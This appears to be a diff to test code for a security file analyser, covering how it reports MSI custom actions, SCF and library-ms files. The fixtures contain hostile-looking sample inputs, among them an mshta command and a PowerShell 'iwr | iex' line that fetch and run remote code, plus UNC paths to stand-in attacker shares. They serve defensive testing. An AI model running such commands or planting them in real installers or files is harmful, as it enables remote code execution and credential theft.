@@ -137,12 +137,24 @@ test('MSI: custom actions from the analyser\'s rows; an inline script becomes a 
     externalRefs: [], metadata: { customActionCount: 2 },
   };
   const g = groups(f, 'msi');
-  assert.deepEqual(host(g['msi.customActions'].columns), ['Action', 'Type', 'Kind', 'Source', 'Target', 'Flags', 'Severity']);
+  assert.deepEqual(host(g['msi.customActions'].columns), ['Action', 'Type', 'Kind', 'Source', 'Target', 'Runs', 'Flags', 'Severity']);
   assert.equal(g['msi.customActions'].rows[0][4], 'cmd /c calc');
   const r = build(f, 'msi');
   const s = r.root.children.find(c => c.kind === 'script');
   assert.equal(s.name, 'Js');
   assert.equal(s.bodies[0].lang, 'javascript');
+});
+
+test('MSI: a command line longer than a report value is a text node whole, the Target\'s own included', () => {
+  const MSI = loadModules(['src/constants.js', 'src/inner-files.js', 'src/renderers/ole-cfb-parser.js', 'src/renderers/msi-renderer.js'], { expose: ['MsiRenderer'] });
+  const line = 'mshta http://evil.example.invalid/a.hta ' + 'A'.repeat(9000);
+  const a = new MSI.MsiRenderer()._assessCustomAction({ Action: 'Long', Type: 0x22, Source: 'TempFolder', Target: line },
+    { props: new Map(), binaries: new Map(), rows: [], helperCache: new Map() });
+  const f = { msiCustomActions: [a.fact], externalRefs: [], metadata: { customActionCount: 1 } };
+  const r = build(f, 'msi');
+  const s = r.root.children.find(c => c.kind === 'script' && c.name === 'Long');
+  assert.ok(s, 'a text node');
+  assert.equal(r.bodies[s.bodies[0].id], line);
 });
 
 test('X.509, JAR, ClickOnce, MSIX and browser extensions', () => {
@@ -206,7 +218,7 @@ test('MOF, XSLT, SCF and library-ms: the analysers record structured data', () =
   const sc = new ctx.ScfRenderer().analyzeForSecurity(enc('[Shell]\nCommand=2\nIconFile=\\\\evil.example\\s\\i.ico\n'), 'x.scf');
   const sg = groups(sc, 'scf');
   assert.equal(pairs(sg['scf.Shell']).IconFile, '\\\\evil.example\\s\\i.ico');
-  assert.equal(sg['scf.Shell'].keys, 'file');
+  assert.equal(sg['scf.Shell'].keys, 'mixed', 'the section name in the title is the file\'s');
 
   const lm = new ctx.LibraryMsRenderer().analyzeForSecurity(enc(
     '<libraryDescription><simpleLocation><url>\\\\evil.example\\share</url></simpleLocation></libraryDescription>'), 'x.library-ms');
@@ -271,4 +283,13 @@ test('email: recorded bodies can stand in for the file\'s raw text', () => {
   assert.deepEqual(host(g['html.forms'].rows), [['https://x.example/login', 'POST', true]]);
   assert.deepEqual(host(g['hta.scripts'].rows), [['VBScript', 3, 40]]);
   assert.deepEqual(host(LoupeReportSchema.validate(r)), []);
+});
+
+test('MSI: a command line longer than a report value is a text of its own', () => {
+  const long = 'powershell -c "iwr https://x.invalid/a | iex" ' + 'A'.repeat(5000);
+  const f = { msiCustomActions: [{ action: 'Big', type: '0x0c01', kind: 'DLL', source: 'WixCA', target: 'WixQuietExec64', runs: long, severity: 'critical' }], externalRefs: [], metadata: {} };
+  const r = build(f, 'msi');
+  const s = r.root.children.find(c => c.kind === 'script' && c.name === 'Big');
+  assert.ok(s, 'a node for it');
+  assert.equal(r.bodies[s.bodies[0].id], long);
 });
